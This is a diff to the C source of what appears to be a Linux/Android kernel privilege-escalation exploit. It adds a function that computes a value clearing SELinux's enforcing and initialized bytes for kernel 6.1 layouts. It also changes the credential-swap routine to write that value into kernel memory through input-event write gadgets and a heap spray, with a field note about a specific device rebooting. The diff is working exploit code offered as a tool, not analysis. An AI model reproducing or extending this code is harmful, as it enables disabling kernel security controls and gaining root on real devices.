@@ -262,6 +262,24 @@ static unsigned sel_restore_word(void) {
     w |= 1u << (8 * io);
     return w;
 }
+/* Build the permissive-storage word without assuming the 6.6 layout.
+ * 6.1 keeps initialized@+2 (6.6 has it at @+1); the old fixed
+ * 0x01010000 left 6.1's initialized byte set, so SELinux hooks stayed
+ * live during the cred swap window and dereferenced real_cred while the
+ * record's type word was still in its high half (field: GT5 Pro 6.1
+ * rebooted right after "fake cred", before the first swap log). */
+static unsigned sel_permissive_word(void) {
+    int eo = (int)g_prof.selinux_enforcing_off;
+    int io = (int)g_prof.selinux_initialized_off;
+    unsigned w = g_sel_orig_ok ? g_sel_orig : (unsigned)SEL_RESTORE;
+
+    if (eo >= 0 && eo < 4)
+        w &= ~(0xffu << (8 * eo));
+    if (io >= 0 && io < 4)
+        w &= ~(0xffu << (8 * io));
+    return w;
+}
+
 #define CAP_FULL          (g_prof.cap_full_mask)
 #define CAP_FULL_HI       ((unsigned)(CAP_FULL >> 32))
 #define CAP_LOW_MASK      ((1ULL << g_prof.cap_last_cap) - 1)
@@ -4786,17 +4804,26 @@ static int run_real_cred(struct anchor *a, unsigned long long base,
                  * bit on other layouts, and a non-zero fuzz dword makes
                  * input_handle_abs_event() drop the store silently.  See
                  * uchain_abs_defuzz(). */
-                if (g_uchain && !ufail) {
-                    if (uchain_abs_defuzz(&pa, sel, 0, (int)0x01010000u) == 0 &&
-                        uchain_abs_defuzz(&pa, sel + 4, 0,
-                                          (int)0x01000001u) == 0)
+                {
+                    unsigned w0 = sel_permissive_word();
+                    unsigned w1 = g_sel_orig_ok ? g_sel_orig2 : 0x01000001u;
+
+                    PLOG("sel permissive w0=%#x io_off=%u eo_off=%u orig_ok=%d\n",
+                         w0, (unsigned)g_prof.selinux_initialized_off,
+                         (unsigned)g_prof.selinux_enforcing_off,
+                         g_sel_orig_ok);
+                    if (g_uchain && !ufail) {
+                        if (uchain_abs_defuzz(&pa, sel, 0, (int)w0) == 0 &&
+                            uchain_abs_defuzz(&pa, sel + 4, 0,
+                                              (int)w1) == 0)
+                            wrote = 1;
+                    } else if (pchain_abs_defuzz(&pa, sel, 0,
+                                                  (int)w0, spray_n) == 0 &&
+                               pchain_abs_defuzz(&pa, sel + 4, 0,
+                                                 (int)w1, spray_n) == 0) {
+                        spray_drain();
                         wrote = 1;
-                } else if (pchain_abs_defuzz(&pa, sel, 0,
-                                              (int)0x01010000u, spray_n) == 0 &&
-                           pchain_abs_defuzz(&pa, sel + 4, 0,
-                                             (int)0x01000001u, spray_n) == 0) {
-                    spray_drain();
-                    wrote = 1;
+                    }
                 }
                 if (!wrote)
                     break;
